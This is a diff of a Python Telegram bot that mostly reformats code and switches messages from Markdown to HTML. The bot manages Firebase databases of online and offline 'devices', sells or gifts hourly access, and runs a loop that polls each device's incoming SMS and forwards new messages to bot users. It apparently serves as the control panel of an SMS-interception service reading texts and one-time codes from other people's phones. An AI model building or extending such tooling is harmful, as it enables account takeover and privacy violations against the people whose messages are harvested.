-        reply_markup=device_actions_kb(device_id, "online"))
+        q,
+        text_msg,
+        parse_mode="HTML",
+        reply_markup=device_actions_kb(device_id, "online"),
+    )
 
 
 # ============================================================
@@ -1924,8 +2268,10 @@ async def admin_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
         return
     _stop_admin_panel_live_task(uid)
     await update.message.reply_text(
-        f"🛠 *{BRAND_NAME} — Admin Panel*\n\nSelect an action:",
-        parse_mode="Markdown", reply_markup=admin_panel_kb())
+        f"🛠 <b>{BRAND_NAME} — Admin Panel</b>\n\nSelect an action:",
+        parse_mode="HTML",
+        reply_markup=admin_panel_kb(),
+    )
 
 
 # ============================================================
@@ -1939,31 +2285,40 @@ async def captcha_input(update: Update, context: ContextTypes.DEFAULT_TYPE):
         answer = int(re.sub(r"\D", "", raw))
     except ValueError:
         await update.message.reply_text(
-            _bold_blockquote("❌ 𝐖𝐑𝐎𝐍𝐆 𝐀𝐍𝐒𝐖𝐄𝐑\n\n🧮 Sirf number bhejein."),
-            parse_mode="HTML")
+            _bold_blockquote(
+                "❌ 𝐖𝐑𝐎𝐍𝐆 𝐀𝐍𝐒𝐖𝐄𝐑\n\n🧮 Sirf number bhejein."
+            ),
+            parse_mode="HTML",
+        )
         return
     if answer != context.user_data.get("force_join_captcha"):
         question, new_answer = _new_math_captcha()
         context.user_data["force_join_captcha"] = new_answer
         await update.message.reply_text(
             _bold_blockquote(f"❌ 𝐖𝐑𝐎𝐍𝐆 𝐀𝐍𝐒𝐖𝐄𝐑\n\n🧮 Try: {question} = ?"),
-            parse_mode="HTML")
+            parse_mode="HTML",
+        )
         return
     context.user_data.pop("force_join_captcha", None)
     context.user_data["force_join_verified"] = True
     verified_access_users.add(update.effective_user.id)
 
     await update.message.reply_text(
-        _bold_blockquote("✅ 𝐒𝐄𝐂𝐔𝐑𝐈𝐓𝐘 𝐕𝐄𝐑𝐈𝐅𝐈𝐄𝐃\n\n✅ Access granted!"),
-        parse_mode="HTML")
+        _bold_blockquote(
+            "✅ 𝐒𝐄𝐂𝐔𝐑𝐈𝐓𝐘 𝐕𝐄𝐑𝐈𝐅𝐈𝐄𝐃\n\n✅ Access granted!"
+        ),
+        parse_mode="HTML",
+    )
 
     if not await _require_access(update, context):
         return
 
     await _send_main_menu(
-        context, update.effective_chat.id,
+        context,
+        update.effective_chat.id,
         update.effective_user.first_name or "User",
-        update.effective_user.id)
+        update.effective_user.id,
+    )
 
 
 # ============================================================
@@ -1977,26 +2332,31 @@ async def admin_text_input(update: Update, context: ContextTypes.DEFAULT_TYPE):
         return
     text = (update.message.text or "").strip()
 
-    # ---------- GIFT SINGLE ----------
     if action == "gift_single":
         parts = text.split()
         if len(parts) != 2:
             await update.message.reply_text(
-                "❌ Format: `<user_id> <hours>`\nExample: `123456789 5`",
-                parse_mode="Markdown", reply_markup=admin_gift_kb())
+                "❌ Format: <code>&lt;user_id&gt; &lt;hours&gt;</code>\n"
+                "Example: <code>123456789 5</code>",
+                parse_mode="HTML",
+                reply_markup=admin_gift_kb(),
+            )
             return
         try:
             target_uid = int(parts[0].strip())
             hours = float(parts[1].strip())
         except (ValueError, TypeError):
             await update.message.reply_text(
-                "❌ Invalid user ID or hours. Example: `123456789 5`",
-                parse_mode="Markdown", reply_markup=admin_gift_kb())
+                "❌ Invalid user ID or hours. Example: <code>123456789 5</code>",
+                parse_mode="HTML",
+                reply_markup=admin_gift_kb(),
+            )
             return
         if hours <= 0 or hours > GIFT_ACCESS_MAX_HOURS:
             await update.message.reply_text(
                 f"❌ Hours 1 se {GIFT_ACCESS_MAX_HOURS} ke beech hone chahiye.",
-                reply_markup=admin_gift_kb())
+                reply_markup=admin_gift_kb(),
+            )
             return
         seconds = int(hours * 3600)
         _ensure_user_record(target_uid)
@@ -2011,33 +2371,39 @@ async def admin_text_input(update: Update, context: ContextTypes.DEFAULT_TYPE):
                     "🎁 𝐀𝐂𝐂𝐄𝐒𝐒 𝐆𝐈𝐅𝐓𝐄𝐃\n\n"
                     f"⏳ 𝗚𝗶𝗳𝘁𝗲𝗱 𝗧𝗶𝗺𝗲 : {hours:g} 𝗛𝗼𝘂𝗿𝘀\n"
                     f"📊 𝗡𝗲𝘄 𝗔𝗰𝗰𝗲𝘀𝘀 : {remaining}\n\n"
-                    "✅ 𝗬𝗼𝘂 𝗰𝗮𝗻 𝗻𝗼𝘄 𝘂𝘀𝗲 𝘁𝗵𝗲 𝗯𝗼𝘁."),
-                parse_mode="HTML")
+                    "✅ 𝗬𝗼𝘂 𝗰𝗮𝗻 𝗻𝗼𝘄 𝘂𝘀𝗲 𝘁𝗵𝗲 𝗯𝗼𝘁."
+                ),
+                parse_mode="HTML",
+            )
             notified = True
         except Exception as exc:
             logger.info("gift notify failed for %s: %s", target_uid, exc)
         await update.message.reply_text(
-            f"✅ *Access Gifted*\n\n"
-            f"👤 User: `{target_uid}`\n"
-            f"⏳ Hours: `{hours:g}`\n"
-            f"📊 New Access: `{remaining}`\n"
-            f"📨 Notified: `{'Yes' if notified else 'No'}`",
-            parse_mode="Markdown", reply_markup=admin_panel_kb())
+            f"✅ <b>Access Gifted</b>\n\n"
+            f"👤 User: <code>{target_uid}</code>\n"
+            f"⏳ Hours: <code>{hours:g}</code>\n"
+            f"📊 New Access: <code>{_esc(remaining)}</code>\n"
+            f"📨 Notified: <code>{'Yes' if notified else 'No'}</code>",
+            parse_mode="HTML",
+            reply_markup=admin_panel_kb(),
+        )
         return
 
-    # ---------- GIFT ALL ----------
     if action == "gift_all":
         try:
             hours = float(text.strip())
         except (ValueError, TypeError):
             await update.message.reply_text(
-                "❌ Invalid hours. Example: `5`",
-                parse_mode="Markdown", reply_markup=admin_gift_kb())
+                "❌ Invalid hours. Example: <code>5</code>",
+                parse_mode="HTML",
+                reply_markup=admin_gift_kb(),
+            )
             return
         if hours <= 0 or hours > GIFT_ACCESS_MAX_HOURS:
             await update.message.reply_text(
                 f"❌ Hours 1 se {GIFT_ACCESS_MAX_HOURS} ke beech hone chahiye.",
-                reply_markup=admin_gift_kb())
+                reply_markup=admin_gift_kb(),
+            )
             return
         seconds = int(hours * 3600)
         context.user_data.pop("admin_action", None)
@@ -2053,45 +2419,55 @@ async def admin_text_input(update: Update, context: ContextTypes.DEFAULT_TYPE):
                         "🎁 𝐀𝐂𝐂𝐄𝐒𝐒 𝐆𝐈𝐅𝐓𝐄𝐃\n\n"
                         f"⏳ 𝗚𝗶𝗳𝘁𝗲𝗱 𝗧𝗶𝗺𝗲 : {hours:g} 𝗛𝗼𝘂𝗿𝘀\n"
                         f"📊 𝗡𝗲𝘄 𝗔𝗰𝗰𝗲𝘀𝘀 : {remaining}\n\n"
-                        "✅ 𝗬𝗼𝘂 𝗰𝗮𝗻 𝗻𝗼𝘄 𝘂𝘀𝗲 𝘁𝗵𝗲 𝗯𝗼𝘁."),
-                    parse_mode="HTML")
+                        "✅ 𝗬𝗼𝘂 𝗰𝗮𝗻 𝗻𝗼𝘄 𝘂𝘀𝗲 𝘁𝗵𝗲 𝗯𝗼𝘁."
+                    ),
+                    parse_mode="HTML",
+                )
                 sent += 1
             except Exception as exc:
                 failed += 1
                 logger.info("gift-all notify failed for %s: %s", target_uid, exc)
         await update.message.reply_text(
-            f"🎁 *Gift All Complete*\n\n"
-            f"⏳ Hours: `{hours:g}`\n"
-            f"👥 Total Users: `{len(known_users)}`\n"
-            f"✅ Notified: `{sent}`\n"
-            f"❌ Failed: `{failed}`",
-            parse_mode="Markdown", reply_markup=admin_panel_kb())
+            f"🎁 <b>Gift All Complete</b>\n\n"
+            f"⏳ Hours: <code>{hours:g}</code>\n"
+            f"👥 Total Users: <code>{len(known_users)}</code>\n"
+            f"✅ Notified: <code>{sent}</code>\n"
+            f"❌ Failed: <code>{failed}</code>",
+            parse_mode="HTML",
+            reply_markup=admin_panel_kb(),
+        )
         return
 
-    # ---------- ADD FIREBASE ----------
     if action == "add_firebase":
         url = normalize_fb_url(text)
         if not url:
             await update.message.reply_text("❌ Invalid Firebase URL.")
             return
         if any(u == url for u, _ in global_fb_list):
-            await update.message.reply_text("⚠️ Already added.", reply_markup=admin_panel_kb())
+            await update.message.reply_text(
+                "⚠️ Already added.", reply_markup=admin_panel_kb()
+            )
             context.user_data.pop("admin_action", None)
             return
         if len(global_fb_list) >= MAX_FIREBASES:
-            await update.message.reply_text(f"❌ Max {MAX_FIREBASES}.",
-                                            reply_markup=admin_panel_kb())
+            await update.message.reply_text(
+                f"❌ Max {MAX_FIREBASES}.", reply_markup=admin_panel_kb()
+            )
             context.user_data.pop("admin_action", None)
             return
         msg = await update.message.reply_text("⏳ Validating Firebase...")
-        session = aiohttp.ClientSession(timeout=aiohttp.ClientTimeout(total=FB_REQUEST_TIMEOUT))
+        session = aiohttp.ClientSession(
+            timeout=aiohttp.ClientTimeout(total=FB_REQUEST_TIMEOUT)
+        )
         try:
             clients, _ = await _try_fetch_clients(session, url)
             ok = bool(clients)
         finally:
             await session.close()
         if not ok:
-            await msg.edit_text("❌ FIREBASE DEAD / empty.", reply_markup=admin_back_kb())
+            await msg.edit_text(
+                "❌ FIREBASE DEAD / empty.", reply_markup=admin_back_kb()
+            )
             return
         new_tag = f"FB{len(global_fb_list) + 1}"
         global_fb_list.append((url, new_tag))
@@ -2104,24 +2480,33 @@ async def admin_text_input(update: Update, context: ContextTypes.DEFAULT_TYPE):
         except Exception:
             pass
         await msg.edit_text(
-            f"✅ *Firebase Added*\n\n🔗 `{new_tag}`\n"
-            f"🟢 Online: `{online}`\n🔴 Offline: `{offline}`\n"
+            f"✅ <b>Firebase Added</b>\n\n🔗 <code>{new_tag}</code>\n"
+            f"🟢 Online: <code>{online}</code>\n🔴 Offline: <code>{offline}</code>\n"
             f"📊 Panels: {len(global_fb_list)}/{MAX_FIREBASES}",
-            parse_mode="Markdown", reply_markup=admin_panel_kb())
+            parse_mode="HTML",
+            reply_markup=admin_panel_kb(),
+        )
         return
 
-    # ---------- ADD CHANNEL ----------
     if action == "add_channel":
         username = text
         if username.startswith("https://t.me/"):
-            username = "@" + username.rstrip("/").rsplit("/", 1)[-1].split("?", 1)[0]
+            username = (
+                "@" + username.rstrip("/").rsplit("/", 1)[-1].split("?", 1)[0]
+            )
         if not re.fullmatch(r"@[A-Za-z0-9_]{5,32}", username):
             await update.message.reply_text(
-                "❌ Valid public channel username bhejein, example: @mychannel")
+                "❌ Valid public channel username bhejein, example: @mychannel"
+            )
             return
-        if any(str(c.get("id")).lower() == username.lower() for c in REQUIRED_CHANNELS):
-            await update.message.reply_text("⚠️ Yeh channel already added hai.",
-                                            reply_markup=admin_panel_kb())
+        if any(
+            str(c.get("id")).lower() == username.lower()
+            for c in REQUIRED_CHANNELS
+        ):
+            await update.message.reply_text(
+                "⚠️ Yeh channel already added hai.",
+                reply_markup=admin_panel_kb(),
+            )
             context.user_data.pop("admin_action", None)
             return
         try:
@@ -2130,21 +2515,25 @@ async def admin_text_input(update: Update, context: ContextTypes.DEFAULT_TYPE):
         except Exception as exc:
             logger.warning("admin channel validation failed: %s", exc)
             await update.message.reply_text(
-                "❌ Channel nahi mila ya bot ko access nahi hai.")
+                "❌ Channel nahi mila ya bot ko access nahi hai."
+            )
             return
-        REQUIRED_CHANNELS.append({
-            "id": username,
-            "label": title,
-            "url": f"https://t.me/{username.lstrip('@')}",
-        })
+        REQUIRED_CHANNELS.append(
+            {
+                "id": username,
+                "label": title,
+                "url": f"https://t.me/{username.lstrip('@')}",
+            }
+        )
         _save_required_channels()
         context.user_data.pop("admin_action", None)
         await update.message.reply_text(
-            f"✅ Force-join channel added: *{title}*",
-            parse_mode="Markdown", reply_markup=admin_panel_kb())
+            f"✅ Force-join channel added: <b>{_esc(title)}</b>",
+            parse_mode="HTML",
+            reply_markup=admin_panel_kb(),
+        )
         return
 
-    # ---------- BROADCAST ----------
     if action == "broadcast":
         context.user_data.pop("admin_action", None)
         sent = failed = 0
@@ -2157,7 +2546,8 @@ async def admin_text_input(update: Update, context: ContextTypes.DEFAULT_TYPE):
                 logger.info("broadcast failed for %s: %s", target_uid, exc)
         await update.message.reply_text(
             f"📢 Broadcast complete.\n\n✅ Sent: {sent}\n❌ Failed: {failed}",
-            reply_markup=admin_panel_kb())
+            reply_markup=admin_panel_kb(),
+        )
 
 
 async def text_router(update: Update, context: ContextTypes.DEFAULT_TYPE):
@@ -2174,8 +2564,11 @@ async def text_router(update: Update, context: ContextTypes.DEFAULT_TYPE):
 # ============================================================
 async def _delete_monitor_messages(bot, uid: int, chat_id: int, message_ids=None):
     state = sms_monitor_state.get(uid, {})
-    ids = list(message_ids if message_ids is not None
-               else state.get("sent_message_ids", []))
+    ids = list(
+        message_ids
+        if message_ids is not None
+        else state.get("sent_message_ids", [])
+    )
     if not ids:
         return
     for message_id in ids:
@@ -2200,7 +2593,6 @@ async def _delete_monitor_status_message(bot, uid: int, chat_id: int):
 
 
 def touch_sms_monitor(uid: int):
-    """Reset idle timer whenever user taps a button."""
     state = sms_monitor_state.get(uid)
     if state:
         state["last_activity"] = time.monotonic()
@@ -2215,7 +2607,9 @@ def stop_sms_monitor(uid: int):
         if bot and chat_id:
             message_ids = list(state.get("sent_message_ids", []))
             if message_ids:
-                asyncio.create_task(_delete_monitor_messages(bot, uid, chat_id, message_ids))
+                asyncio.create_task(
+                    _delete_monitor_messages(bot, uid, chat_id, message_ids)
+                )
             asyncio.create_task(_delete_monitor_status_message(bot, uid, chat_id))
     if task and not task.done():
         task.cancel()
@@ -2227,8 +2621,14 @@ def _msg_fingerprint(ts_key: str, m: dict) -> str:
     body = _extract_msg_body(m)
     tval = ""
     if isinstance(m, dict):
-        for k in ("time", "timestamp", "receivedTime", "sentTime",
-                  "dateTime", "createdAt"):
+        for k in (
+            "time",
+            "timestamp",
+            "receivedTime",
+            "sentTime",
+            "dateTime",
+            "createdAt",
+        ):
             v = m.get(k)
             if v is not None and str(v).strip():
                 tval = str(v).strip()
@@ -2236,13 +2636,22 @@ def _msg_fingerprint(ts_key: str, m: dict) -> str:
     return f"{ts_key}|{sender}|{body}|{tval}"
 
 
-async def _sms_monitor_loop(bot, uid: int, chat_id: int, device_id: str,
-                             unlimited: bool = False,
-                             baseline_fingerprints=None,
-                             fb_url: str = "", task_token=None, state: dict = None):
+async def _sms_monitor_loop(
+    bot,
+    uid: int,
+    chat_id: int,
+    device_id: str,
+    unlimited: bool = False,
+    baseline_fingerprints=None,
+    fb_url: str = "",
+    task_token=None,
+    state: dict = None,
+):
     started = time.monotonic()
     seen_fingerprints = set(baseline_fingerprints or ())
-    session = aiohttp.ClientSession(timeout=aiohttp.ClientTimeout(total=FB_REQUEST_TIMEOUT))
+    session = aiohttp.ClientSession(
+        timeout=aiohttp.ClientTimeout(total=FB_REQUEST_TIMEOUT)
+    )
     real_cid = device_id
     resolved_fb_url = fb_url
     stop_reason = None
@@ -2252,39 +2661,61 @@ async def _sms_monitor_loop(bot, uid: int, chat_id: int, device_id: str,
             resolved_fb_url = (
                 (state or {}).get("fb_url")
                 or sms_monitor_state.get(uid, {}).get("fb_url")
-                or _find_fb_url_by_tag(uid, tag))
+                or _find_fb_url_by_tag(uid, tag)
+            )
         if not resolved_fb_url:
             return
         url_with_query = build_fb_endpoint(
-            resolved_fb_url, f"messages/{real_cid}",
-            query='orderBy="$key"&limitToLast=50')
+            resolved_fb_url,
+            f"messages/{real_cid}",
+            query='orderBy="$key"&limitToLast=50',
+        )
         url_plain = build_fb_endpoint(resolved_fb_url, f"messages/{real_cid}")
         while True:
-            if not unlimited and (time.monotonic() - started >= SMS_MONITOR_DURATION):
+            if not unlimited and (
+                time.monotonic() - started >= SMS_MONITOR_DURATION
+            ):
                 break
             current_state = sms_monitor_state.get(uid)
             if current_state is None or current_state is not state:
                 break
             if unlimited and uid not in ADMIN_IDS:
                 last_activity = current_state.get("last_activity", started)
-                if (time.monotonic() - last_activity) >= SMS_MONITOR_IDLE_TIMEOUT:
+                if (
+                    time.monotonic() - last_activity
+                ) >= SMS_MONITOR_IDLE_TIMEOUT:
                     stop_reason = "idle"
                     break
             if uid not in ADMIN_IDS and not has_access(uid):
                 stop_reason = "revoked"
                 break
-            data, status, err = await fb_get_json(session, url_with_query,
-                                                   retries=0, timeout=6)
-            if status != "SUCCESS" or not isinstance(data, (dict, list)) or not data:
-                data, status, err = await fb_get_json(session, url_plain,
-                                                       retries=0, timeout=6)
-            if status != "SUCCESS" or not isinstance(data, (dict, list)) or not data:
+            data, status, err = await fb_get_json(
+                session, url_with_query, retries=0, timeout=6
+            )
+            if (
+                status != "SUCCESS"
+                or not isinstance(data, (dict, list))
+                or not data
+            ):
+                data, status, err = await fb_get_json(
+                    session, url_plain, retries=0, timeout=6
+                )
+            if (
+                status != "SUCCESS"
+                or not isinstance(data, (dict, list))
+                or not data
+            ):
                 await asyncio.sleep(SMS_MONITOR_INTERVAL)
                 continue
             pairs = _newest_with_keys(data, limit=50)
-            current_fps = [(k, m, _msg_fingerprint(k, m)) for k, m in pairs]
-            new_msgs = [(k, m, fp) for k, m, fp in current_fps
-                        if fp not in seen_fingerprints]
+            current_fps = [
+                (k, m, _msg_fingerprint(k, m)) for k, m in pairs
+            ]
+            new_msgs = [
+                (k, m, fp)
+                for k, m, fp in current_fps
+                if fp not in seen_fingerprints
+            ]
             new_msgs.sort(key=lambda x: str(x[0]))
             for ts_key, m, fp in new_msgs:
                 sender = _extract_msg_sender(m)
@@ -2309,15 +2740,21 @@ async def _sms_monitor_loop(bot, uid: int, chat_id: int, device_id: str,
                     sent_message = await bot.send_message(
                         chat_id=chat_id,
                         text=_bold_blockquote(alert_text),
-                        parse_mode="HTML")
+                        parse_mode="HTML",
+                    )
                     seen_fingerprints.add(fp)
                     state = sms_monitor_state.get(uid)
                     if state is not None and state is current_state:
                         state.setdefault("sent_message_ids", []).append(
-                            sent_message.message_id)
+                            sent_message.message_id
+                        )
                 except Exception as e:
-                    logger.error("[SMS MONITOR] notify error uid=%s err=%r",
-                                 uid, e, exc_info=True)
+                    logger.error(
+                        "[SMS MONITOR] notify error uid=%s err=%r",
+                        uid,
+                        e,
+                        exc_info=True,
+                    )
             if len(seen_fingerprints) > 500:
                 seen_fingerprints = set(fp for _, _, fp in current_fps)
             await asyncio.sleep(SMS_MONITOR_INTERVAL)
@@ -2328,10 +2765,14 @@ async def _sms_monitor_loop(bot, uid: int, chat_id: int, device_id: str,
             try:
                 await bot.send_message(
                     chat_id=chat_id,
-                    text=("⏱️ *SMS Monitor Auto-Stopped*\n\n"
-                          "✅ Time poora ho gaya.\n"
-                          "▶️ Dobara GENERATE NUMBER dabao."),
-                    parse_mode="Markdown", reply_markup=connect_inline_kb())
+                    text=(
+                        "⏱️ <b>SMS Monitor Auto-Stopped</b>\n\n"
+                        "✅ Time poora ho gaya.\n"
+                        "▶️ Dobara GENERATE NUMBER dabao."
+                    ),
+                    parse_mode="HTML",
+                    reply_markup=connect_inline_kb(),
+                )
             except Exception as e:
                 logger.error(f"auto-stop notify: {e}")
         elif stop_reason == "idle":
@@ -2343,9 +2784,11 @@ async def _sms_monitor_loop(bot, uid: int, chat_id: int, device_id: str,
                     text=_bold_blockquote(
                         "⏱️ 𝗠𝗢𝗡𝗜𝗧𝗢𝗥 𝗔𝗨𝗧𝗢-𝗦𝗧𝗢𝗣𝗣𝗘𝗗\n\n"
                         "⚠️ 𝟭𝟬 𝗺𝗶𝗻𝘂𝘁𝗲𝘀 𝘀𝗲 𝗸𝗼𝗶 𝗯𝘂𝘁𝘁𝗼𝗻 𝗻𝗮𝗵𝗶 𝗱𝗮𝗯𝗮𝘆𝗮\n\n"
-                        "🔄 𝗔𝗰𝗰𝗲𝘀𝘀 𝗮𝗴𝗮𝗶𝗻 𝗸𝗲 𝗹𝗶𝘆𝗲 /start 𝗱𝗮𝗯𝗮𝗼 𝗮𝘂𝗿 𝗻𝗮𝘆𝗮 𝗺𝗼𝗻𝗶𝘁𝗼𝗿 𝘀𝘁𝗮𝗿𝘁 𝗸𝗮𝗿𝗼."),
+                        "🔄 𝗔𝗰𝗰𝗲𝘀𝘀 𝗮𝗴𝗮𝗶𝗻 𝗸𝗲 𝗹𝗶𝘆𝗲 /start 𝗱𝗮𝗯𝗮𝗼 𝗮𝘂𝗿 𝗻𝗮𝘆𝗮 𝗺𝗼𝗻𝗶𝘁𝗼𝗿 𝘀𝘁𝗮𝗿𝘁 𝗸𝗮𝗿𝗼."
+                    ),
                     parse_mode="HTML",
-                    reply_markup=connect_inline_kb())
+                    reply_markup=connect_inline_kb(),
+                )
             except Exception as e:
                 logger.error(f"idle-stop notify: {e}")
         elif stop_reason == "revoked":
@@ -2357,15 +2800,19 @@ async def _sms_monitor_loop(bot, uid: int, chat_id: int, device_id: str,
                     text=_bold_blockquote(
                         "⛔ 𝗠𝗢𝗡𝗜𝗧𝗢𝗥 𝗦𝗧𝗢𝗣𝗣𝗘𝗗\n\n"
                         "⚠️ 𝗬𝗼𝘂𝗿 𝗮𝗰𝗰𝗲𝘀𝘀 𝗵𝗮𝘀 𝗯𝗲𝗲𝗻 𝗿𝗲𝘃𝗼𝗸𝗲𝗱.\n\n"
-                        "🔗 𝗥𝗲𝗷𝗼𝗶𝗻 𝗮𝗹𝗹 𝗰𝗵𝗮𝗻𝗻𝗲𝗹𝘀 𝗮𝗻𝗱 𝘀𝗲𝗻𝗱 /start"),
+                        "🔗 𝗥𝗲𝗷𝗼𝗶𝗻 𝗮𝗹𝗹 𝗰𝗵𝗮𝗻𝗻𝗲𝗹𝘀 𝗮𝗻𝗱 𝘀𝗲𝗻𝗱 /start"
+                    ),
                     parse_mode="HTML",
-                    reply_markup=connect_inline_kb())
+                    reply_markup=connect_inline_kb(),
+                )
             except Exception as e:
                 logger.error(f"revoke-stop notify: {e}")
     except asyncio.CancelledError:
         raise
     except Exception as e:
-        logger.error("[SMS MONITOR] crashed uid=%s err=%r", uid, e, exc_info=True)
+        logger.error(
+            "[SMS MONITOR] crashed uid=%s err=%r", uid, e, exc_info=True
+        )
     finally:
         try:
             await session.close()
@@ -2377,27 +2824,51 @@ async def _sms_monitor_loop(bot, uid: int, chat_id: int, device_id: str,
             sms_monitor_tasks.pop(uid, None)
 
 
-def start_sms_monitor(bot, uid: int, chat_id: int, device_id: str,
-                       unlimited: bool = False, baseline_fingerprints=None,
-                       fb_url: str = ""):
+def start_sms_monitor(
+    bot,
+    uid: int,
+    chat_id: int,
+    device_id: str,
+    unlimited: bool = False,
+    baseline_fingerprints=None,
+    fb_url: str = "",
+):
     stop_sms_monitor(uid)
     task_token = object()
     now = time.monotonic()
     state = {
-        "device_id": device_id, "chat_id": chat_id,
-        "sent_message_ids": [], "bot": bot, "unlimited": unlimited,
+        "device_id": device_id,
+        "chat_id": chat_id,
+        "sent_message_ids": [],
+        "bot": bot,
+        "unlimited": unlimited,
         "baseline_fingerprints": set(baseline_fingerprints or ()),
-        "fb_url": fb_url, "task_token": task_token,
+        "fb_url": fb_url,
+        "task_token": task_token,
         "last_activity": now,
     }
     sms_monitor_state[uid] = state
-    task = asyncio.create_task(_sms_monitor_loop(
-        bot, uid, chat_id, device_id, unlimited=unlimited,
-        baseline_fingerprints=baseline_fingerprints,
-        fb_url=fb_url, task_token=task_token, state=state))
+    task = asyncio.create_task(
+        _sms_monitor_loop(
+            bot,
+            uid,
+            chat_id,
+            device_id,
+            unlimited=unlimited,
+            baseline_fingerprints=baseline_fingerprints,
+            fb_url=fb_url,
+            task_token=task_token,
+            state=state,
+        )
+    )
     sms_monitor_tasks[uid] = task
-    logger.info("[SMS MONITOR] started uid=%s device=%s fb_url=%s baseline_count=%d",
-                uid, device_id, fb_url, len(baseline_fingerprints or ()))
+    logger.info(
+        "[SMS MONITOR] started uid=%s device=%s fb_url=%s baseline_count=%d",
+        uid,
+        device_id,
+        fb_url,
+        len(baseline_fingerprints or ()),
+    )
 
 
 def _parse_prefixed(device_id: str):
@@ -2428,10 +2899,14 @@ def _admin_only(uid: int) -> bool:
 
 async def _admin_show_firebases(q):
     text = _build_admin_fb_text()
-    await q.edit_message_text(text, parse_mode="Markdown",
-                              reply_markup=admin_firebases_kb())
+    await q.edit_message_text(
+        text,
+        parse_mode="HTML",
+        reply_markup=admin_firebases_kb(),
+    )
     await _start_admin_panel_live_task(
-        q.bot, q.from_user.id, q.message.chat_id, q.message.message_id)
+        q.bot, q.from_user.id, q.message.chat_id, q.message.message_id
+    )
 
 
 async def admin_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
@@ -2444,66 +2919,81 @@ async def admin_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
     await q.answer()
     data = q.data
 
-    if not (data == "admin_manage_fb"
-            or data.startswith("admin_fb_refresh:")
-            or data.startswith("admin_fb_info:")
-            or data.startswith("admin_fb_delete:")):
+    if not (
+        data == "admin_manage_fb"
+        or data.startswith("admin_fb_refresh:")
+        or data.startswith("admin_fb_info:")
+        or data.startswith("admin_fb_delete:")
+    ):
         _stop_admin_panel_live_task(uid)
 
     if data == "admin_gift_access":
         await q.edit_message_text(
-            "🎁 *Gift Access*\n\n"
+            "🎁 <b>Gift Access</b>\n\n"
             "Kaise gift karna hai?\n\n"
-            "👤 *Single User* — ek user ko hours ke hisaab se access do\n"
-            "👥 *All Users* — sabhi users ko same hours do\n\n"
+            "👤 <b>Single User</b> — ek user ko hours ke hisaab se access do\n"
+            "👥 <b>All Users</b> — sabhi users ko same hours do\n\n"
             "Neeche se option chuno:",
-            parse_mode="Markdown", reply_markup=admin_gift_kb())
+            parse_mode="HTML",
+            reply_markup=admin_gift_kb(),
+        )
         return
 
     if data == "admin_gift_single":
         context.user_data["admin_action"] = "gift_single"
         await q.edit_message_text(
-            "👤 *Gift Single User*\n\n"
+            "👤 <b>Gift Single User</b>\n\n"
             "Format bhejein:\n"
-            "`<user_id> <hours>`\n\n"
+            "<code>&lt;user_id&gt; &lt;hours&gt;</code>\n\n"
             "Example:\n"
-            "`123456789 5`\n\n"
+            "<code>123456789 5</code>\n\n"
             "Iska matlab: user 123456789 ko 5 ghante ka access.\n\n"
-            "📌 *Hours float bhi ho sakte hain* (e.g. `0.5` = 30 min)",
-            parse_mode="Markdown", reply_markup=admin_gift_kb())
+            "📌 <b>Hours float bhi ho sakte hain</b> (e.g. <code>0.5</code> = 30 min)",
+            parse_mode="HTML",
+            reply_markup=admin_gift_kb(),
+        )
         return
 
     if data == "admin_gift_all":
         context.user_data["admin_action"] = "gift_all"
         await q.edit_message_text(
-            "👥 *Gift All Users*\n\n"
+            "👥 <b>Gift All Users</b>\n\n"
             f"Sirf hours likh kar bhejein.\n"
-            f"Total users: `{len(known_users)}`\n\n"
+            f"Total users: <code>{len(known_users)}</code>\n\n"
             "Example:\n"
-            "`5`\n\n"
+            "<code>5</code>\n\n"
             "Iska matlab: sabhi users ko 5 ghante ka access.\n\n"
-            "📌 *Hours float bhi ho sakte hain* (e.g. `0.5` = 30 min)",
-            parse_mode="Markdown", reply_markup=admin_gift_kb())
+            "📌 <b>Hours float bhi ho sakte hain</b> (e.g. <code>0.5</code> = 30 min)",
+            parse_mode="HTML",
+            reply_markup=admin_gift_kb(),
+        )
         return
 
     if data == "admin_toggle_maintenance":
         maintenance_mode = not maintenance_mode
         _save_maintenance_mode()
-        notice = (_bold_blockquote("🛠️ 𝗠𝗔𝗜𝗡𝗧𝗘𝗡𝗔𝗡𝗖𝗘 𝗠𝗢𝗗𝗘 𝗢𝗡 ⚙️")
-                  if maintenance_mode
-                  else _bold_blockquote("✅ 𝗕𝗢𝗧 𝗠𝗔𝗜𝗡𝗧𝗘𝗡𝗔𝗡𝗖𝗘 𝗠𝗢𝗗𝗘 𝗢𝗙𝗙"))
+        notice = (
+            _bold_blockquote("🛠️ 𝗠𝗔𝗜𝗡𝗧𝗘𝗡𝗔𝗡𝗖𝗘 𝗠𝗢𝗗𝗘 𝗢𝗡 ⚙️")
+            if maintenance_mode
+            else _bold_blockquote("✅ 𝗕𝗢𝗧 𝗠𝗔𝗜𝗡𝗧𝗘𝗡𝗔𝗡𝗖𝗘 𝗠𝗢𝗗𝗘 𝗢𝗙𝗙")
+        )
         sent = failed = 0
         for target_uid in list(known_users):
             try:
-                await context.bot.send_message(chat_id=target_uid,
-                                                text=notice, parse_mode="HTML")
+                await context.bot.send_message(
+                    chat_id=target_uid, text=notice, parse_mode="HTML"
+                )
                 sent += 1
             except Exception as exc:
                 failed += 1
-                logger.info("maintenance notice failed for %s: %s", target_uid, exc)
+                logger.info(
+                    "maintenance notice failed for %s: %s", target_uid, exc
+                )
         await q.edit_message_text(
             f"{notice}\n\n📨 Sent: {sent}\n❌ Failed: {failed}",
-            parse_mode="HTML", reply_markup=admin_panel_kb())
+            parse_mode="HTML",
+            reply_markup=admin_panel_kb(),
+        )
         return
 
     if data == "admin_toggle_captcha":
@@ -2511,38 +3001,47 @@ async def admin_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
         _save_captcha_enabled()
         await q.edit_message_text(
             f"🔐 Captcha: {'ON' if captcha_enabled else 'OFF'}",
-            reply_markup=admin_panel_kb())
+            reply_markup=admin_panel_kb(),
+        )
         return
 
     if data == "admin_back":
         context.user_data.pop("admin_action", None)
         await q.edit_message_text(
-            f"🛠 *{BRAND_NAME} — Admin Panel*\n\nSelect an action:",
-            parse_mode="Markdown", reply_markup=admin_panel_kb())
+            f"🛠 <b>{BRAND_NAME} — Admin Panel</b>\n\nSelect an action:",
+            parse_mode="HTML",
+            reply_markup=admin_panel_kb(),
+        )
         return
 
     if data == "admin_stats":
         await q.edit_message_text(
-            f"📊 *{BRAND_NAME} — Bot Statistics*\n\n"
-            f"👥 Total users: `{len(known_users)}`\n"
